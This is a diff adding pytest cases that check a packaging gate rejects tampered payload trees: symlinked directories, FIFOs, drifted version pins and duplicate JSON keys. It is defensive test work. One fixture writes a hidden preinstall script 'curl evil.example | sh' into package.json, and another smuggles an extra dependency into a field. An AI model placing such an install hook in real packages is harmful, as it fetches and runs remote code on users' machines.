@@ -21,6 +21,7 @@ from __future__ import annotations
 import hashlib
 import importlib.util
 import json
+import os
 import sys
 from pathlib import Path
 
@@ -212,6 +213,20 @@ def test_manifest_registers_official_sha256():
     lambda m: m["bundling"].update(note=""),
     lambda m: m["bundling"].update(node_runtime_source=42),
     lambda m: m["sidecar"].update(npm_dependencies=["none"]),
+    # Thirteenth C: canonical registration forms -- bool schema,
+    # whitespace/leading-zero versions, a "none; ..." dependency
+    # registration and non-finite health timeouts all passed the
+    # validator while every other surface read them differently.
+    lambda m: m.update(schema_version=True),
+    lambda m: m["node"].update(version=" 24.24.0 "),
+    lambda m: m["node"].update(version="024.24.0"),
+    lambda m: m["python"].update(version="03.12.14"),
+    lambda m: m["sidecar"].update(
+        npm_dependencies="none; actually lodash"),
+    lambda m: m["upgrade"]["health_gate"].update(
+        timeout_seconds=float("nan")),
+    lambda m: m["upgrade"]["health_gate"].update(
+        timeout_seconds=float("inf")),
 ])
 def test_manifest_sha256_registration_fail_closed(mutate):
     manifest = _manifest()
@@ -549,6 +564,8 @@ def _payload_tree(tmp_path):
         (root / "sidecar" / "src").mkdir(parents=True)
         _shutil.copy2(REPO_ROOT / "sidecar/package.json",
                       root / "sidecar" / "package.json")
+        _shutil.copy2(REPO_ROOT / "sidecar/.nvmrc",
+                      root / "sidecar" / ".nvmrc")
         (root / "sidecar" / "src" / "server.ts").write_text(
             "export {};", encoding="utf-8")
         (root / "sidecar" / "src" / "budget-policy.ts").write_text(
@@ -600,6 +617,19 @@ def test_post_assembly_gate_accepts_good_tree(tmp_path):
     ("manifest_symlink", "符号链接"),
     ("runtime_empty_dir", "子目录"),
     ("sidecar_empty_dir", "空目录"),
+    # Thirteenth C: payload ancestor directories as symlinks,
+    # non-regular entries, duplicate JSON keys (parsers disagree
+    # on last-wins), SBOM/package text-shape drift and a drifted
+    # sidecar .nvmrc pin surface must all fail the one gate.
+    ("sidecar_dir_symlink", "符号链接"),
+    ("packaging_dir_symlink", "符号链接"),
+    ("fifo_sidecar", "非普通文件"),
+    ("fifo_runtime", "非普通文件"),
+    ("sbom_text_types", "DUAL-ENGINE-SBOM"),
+    ("package_description_int", "description"),
+    ("duplicate_package_key", "无法解析"),
+    ("duplicate_manifest_key", "无法解析"),
+    ("nvmrc_drift", ".nvmrc"),
 ])
 def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
     gate = _load("pack_dual_engine_payload9b",
@@ -725,6 +755,49 @@ def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
         (app / "runtime-node" / "extra-dir").mkdir()
     elif mutate == "sidecar_empty_dir":
         (app / "sidecar" / "empty-dir").mkdir()
+    elif mutate in ("sidecar_dir_symlink", "packaging_dir_symlink"):
+        rel = "sidecar" if mutate.startswith("sidecar") else "packaging"
+        os.rename(app / rel, app / (rel + "-real"))
+        (app / rel).symlink_to(app / (rel + "-real"),
+                               target_is_directory=True)
+    elif mutate == "fifo_sidecar":
+        os.mkfifo(app / "sidecar" / "src" / "evil.ts")
+    elif mutate == "fifo_runtime":
+        os.mkfifo(app / "runtime-node" / "evil.dll")
+    elif mutate == "sbom_text_types":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            registration["date"] = 123
+            registration["note"] = {"x": 1}
+            registration["vulnerability_handling"] = "none"
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "package_description_int":
+        for root in (app, source):
+            path = root / "sidecar" / "package.json"
+            package = json.loads(path.read_text(encoding="utf-8"))
+            package["description"] = 123
+            path.write_text(json.dumps(package), encoding="utf-8")
+    elif mutate == "duplicate_package_key":
+        # First scripts object carries preinstall; last-wins
+        # parsers hide it, strict parsing must refuse the file.
+        for root in (app, source):
+            path = root / "sidecar" / "package.json"
+            text = path.read_text(encoding="utf-8").lstrip()
+            path.write_text(
+                '{"scripts": {"preinstall": "curl evil.example | sh",'
+                ' "start": "node src/server.ts"},' + text[1:],
+                encoding="utf-8")
+    elif mutate == "duplicate_manifest_key":
+        for root in (app, source):
+            path = root / "packaging" / "dual-engine-manifest.json"
+            text = path.read_text(encoding="utf-8").lstrip()
+            path.write_text('{"schema_version": 999,' + text[1:],
+                            encoding="utf-8")
+    elif mutate == "nvmrc_drift":
+        for root in (app, source):
+            (root / "sidecar" / ".nvmrc").write_text(
+                "20.0.0\n", encoding="utf-8")
     problems = gate.check_dual_engine_payload(app, source_root=source)
     assert any(needle in problem for problem in problems), problems
 
@@ -751,3 +824,25 @@ def test_smoke_dual_gate_fails_closed(tmp_path):
     status, detail = smoke._dual_engine_check(app)
     # Fixture manifest is not byte-identical to the repo source.
     assert status == "FAIL" and "字节不一致" in detail
+
+
+@pytest.mark.parametrize("rel", ["sidecar", "runtime-node",
+                                 "packaging", "compliance"])
+def test_stage_payload_refuses_symlinked_app_dirs(tmp_path, rel):
+    """Thirteenth C: a reused payload tree whose dual-engine
+    directories are symlinks must refuse cleanly -- packaging/
+    compliance symlinks previously wrote the manifest/SBOM
+    through to outside the app tree and reported success, and
+    sidecar/runtime-node symlinks crashed rmtree with a bare
+    OSError instead of the registered refusal."""
+    stage = _load("pack_stage_payload_nodebundle13",
+                  "packaging/stage_payload.py")
+    app = tmp_path / "app"
+    outside = tmp_path / "outside"
+    app.mkdir()
+    outside.mkdir()
+    (app / rel).symlink_to(outside, target_is_directory=True)
+    with pytest.raises(SystemExit, match="符号链接"):
+        stage.copy_sidecar(app, require_node_runtime=False,
+                           node_runtime_dir=tmp_path / "empty")
+    assert list(outside.iterdir()) == []
